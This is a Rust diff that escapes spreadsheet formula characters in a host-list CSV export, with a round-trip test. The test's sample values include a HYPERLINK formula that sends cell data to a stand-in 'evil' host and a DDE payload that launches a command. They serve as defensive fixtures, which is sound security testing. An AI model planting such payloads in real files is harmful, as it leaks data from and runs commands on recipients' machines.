@@ -62,23 +62,49 @@ pub fn write_hosts_xlsx(hosts: &[Host], path: &Path) -> AppResult<()> {
     Ok(())
 }
 
+/// The first characters that make a spreadsheet read a CSV cell as a
+/// formula: `=`, `+`, `-` and `@`, plus a tab or carriage return in front of
+/// one. A host's notes or label from an imported file could start with one,
+/// and `=HYPERLINK(...)` or a DDE call would run when the export is opened.
+const FORMULA_STARTS: &[char] = &['=', '+', '-', '@', '\t', '\r'];
+
+/// Whether a cell, after any leading apostrophes, starts like a formula. The
+/// export puts one more apostrophe in front of such a cell, and the import
+/// ([`crate::import`]) takes one off, so every value round-trips: a value that
+/// really started `'=` is written `''=` and read back as `'=`.
+pub fn starts_like_formula(cell: &str) -> bool {
+    cell.trim_start_matches('\'').starts_with(FORMULA_STARTS)
+}
+
+/// A cell as the CSV writes it: inert in a spreadsheet. See
+/// [`starts_like_formula`].
+fn csv_cell(value: &str) -> std::borrow::Cow<'_, str> {
+    if starts_like_formula(value) {
+        format!("'{value}").into()
+    } else {
+        value.into()
+    }
+}
+
 pub fn write_hosts_csv(hosts: &[Host], path: &Path) -> AppResult<()> {
     let mut wtr = csv::Writer::from_path(path)
         .map_err(|e| AppError::State(format!("could not create CSV: {e}")))?;
     wtr.write_record(EXPORT_HEADERS)
         .map_err(|e| AppError::State(format!("CSV write: {e}")))?;
     for h in hosts {
-        wtr.write_record([
+        let port = h.port.to_string();
+        let cells = [
             h.label.as_str(),
             h.hostname.as_str(),
-            &h.port.to_string(),
+            port.as_str(),
             h.username.as_str(),
             h.color.as_str(),
             h.tag.as_deref().unwrap_or(""),
             h.linux_flavor.as_deref().unwrap_or(""),
             h.notes.as_deref().unwrap_or(""),
-        ])
-        .map_err(|e| AppError::State(format!("CSV write: {e}")))?;
+        ];
+        wtr.write_record(cells.iter().map(|c| csv_cell(c).into_owned()))
+            .map_err(|e| AppError::State(format!("CSV write: {e}")))?;
     }
     wtr.flush()?;
     Ok(())
@@ -190,5 +216,50 @@ mod tests {
         assert!(matches!(previews[0].status, crate::import::RowStatus::Ready));
         assert_eq!(previews[0].label, "web-01");
         assert_eq!(previews[0].notes.as_deref(), Some("primary"));
+    }
+
+    /// A cell a spreadsheet would run as a formula is written with an
+    /// apostrophe in front, and the import takes it off again, so the values
+    /// come back exactly, a value that really started with an apostrophe
+    /// included.
+    #[test]
+    fn formula_cells_are_inert_and_still_round_trip() {
+        let notes = [
+            "=HYPERLINK(\"http://evil/\"&A1,\"click\")",
+            "+cmd|' /C calc'!A0",
+            "-2+3",
+            "@SUM(1,1)",
+            "'=already quoted",
+            "''+two",
+            "plain, with a comma",
+            "it's fine",
+            "a=b",
+        ];
+        let conn = open_in_memory().unwrap();
+        for (i, n) in notes.iter().enumerate() {
+            hosts::create(&conn, input(&format!("h-{i}"), Some(n))).unwrap();
+        }
+        let all = hosts::list_all(&conn).unwrap();
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join("hosts.csv");
+        write_hosts_csv(&all, &path).unwrap();
+
+        let mut rdr = csv::Reader::from_path(&path).unwrap();
+        for rec in rdr.records() {
+            let note = rec.unwrap()[7].to_string();
+            let first = note.chars().next();
+            assert!(
+                !matches!(first, Some('=' | '+' | '-' | '@' | '\t' | '\r')),
+                "{note} would run as a formula"
+            );
+        }
+
+        let raw = crate::import::parse_file(&path).unwrap();
+        for (i, n) in notes.iter().enumerate() {
+            let row = raw.iter().find(|r| r.label == format!("h-{i}")).unwrap();
+            assert_eq!(row.notes, *n, "h-{i} did not round-trip");
+        }
+        assert!(!starts_like_formula("it's"));
+        assert!(starts_like_formula("''=x"));
     }
 }
